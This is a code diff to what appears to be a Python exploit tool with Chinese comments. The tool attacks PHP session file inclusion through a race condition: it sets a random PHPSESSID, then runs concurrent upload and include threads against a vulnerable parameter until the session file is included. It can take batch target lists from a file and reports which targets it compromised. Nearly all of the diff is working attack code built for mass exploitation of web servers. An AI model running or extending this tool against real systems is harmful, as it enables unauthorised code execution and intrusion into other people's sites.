@@ -26,7 +26,7 @@ banner = rf"""
  /__|___/__/__/_|_||_\__|
 """
 
-http = exp.http.get_session()
+http = exp.http.get_session(pool_size=25)
 log = exp.log.get_logger()
 
 
@@ -54,7 +54,17 @@ def get_args() -> argparse.Namespace:
     return parser.parse_args()
 
 
-def previsit(target: str): ...
+def previsit(target: str) -> bool:
+    """预访问"""
+    try:
+        http.get(url=target).raise_for_status()
+        return True
+    except Timeout:
+        log.warn("timeout")
+        return False
+    except Exception as e:
+        log.error(f"error: {e}")
+        return False
 
 
 def upload(
@@ -104,10 +114,10 @@ def include(
                 cookies=request_config.cookies,
                 data=request_config.data,
             )
-            if keyword in resp.text:
+            if keyword in resp.text and event.is_set():
+                event.clear()
                 log.ok("session 文件包含成功")
                 log.info(f"返回内容:\n{resp.text}")
-                event.clear()
                 reporter.success.add(target)
         except Timeout:
             log.warn("timeout")
@@ -119,12 +129,13 @@ def include(
             reporter.error.add(target)
 
 
-def attack(target: URL):
-    # TODO: 预访问
+def attack(target: URL, no_previsit: bool):
+    sessid = exp.rand.rand_word(26)
+    http.cookies.set("PHPSESSID", sessid)
 
-    # TODO: 设置 session id
+    if not no_previsit and not previsit(target.url):
+        return
 
-    sessid: str | None = http.cookies.get("PHPSESSID")
     include_path = (Path(config.session.save_path) / f"sess_{sessid}").as_posix()
     vuln_arg = config.vuln.arg
     request_config = copy(config.request)
@@ -142,6 +153,7 @@ def attack(target: URL):
     event = threading.Event()
     keyword = exp.rand.rand_word(12)
 
+    # 创建文件包含线程
     include_threads = exp.mt.create_threads(
         include,
         kwargs={
@@ -152,6 +164,7 @@ def attack(target: URL):
         },
         n=config.include.threads,
     )
+    # 创建文件上传线程
     upload_threads = exp.mt.create_threads(
         upload,
         kwargs={
@@ -161,6 +174,7 @@ def attack(target: URL):
         },
         n=config.upload.threads,
     )
+    # 启动线程并等待结束
     (include_threads + upload_threads).run().join()
 
 
@@ -176,7 +190,6 @@ def main() -> None:
         set_config(tomllib.load(file))
 
     if not args.no_report:
-        # 生成结果存储文件夹
         report_path: Path = Path(
             f"report_{datetime.now().strftime('%y-%m-%d_%H-%M-%S')}"
         )
@@ -188,13 +201,11 @@ def main() -> None:
 
     exp.http.no_warn()
 
-    # 批量
     if args.file:
         urls: Iterator[URL] = exp.fs.parse_lines_iter(args.file, parser=URL)
         for url in urls:
-            attack(url)
-    # 单个目标
+            attack(url, args.no_previsit)
     elif args.url:
-        attack(args.url)
+        attack(URL(args.url), args.no_previsit)
     else:
         log.error("please enter target by `--url` or `--file`")
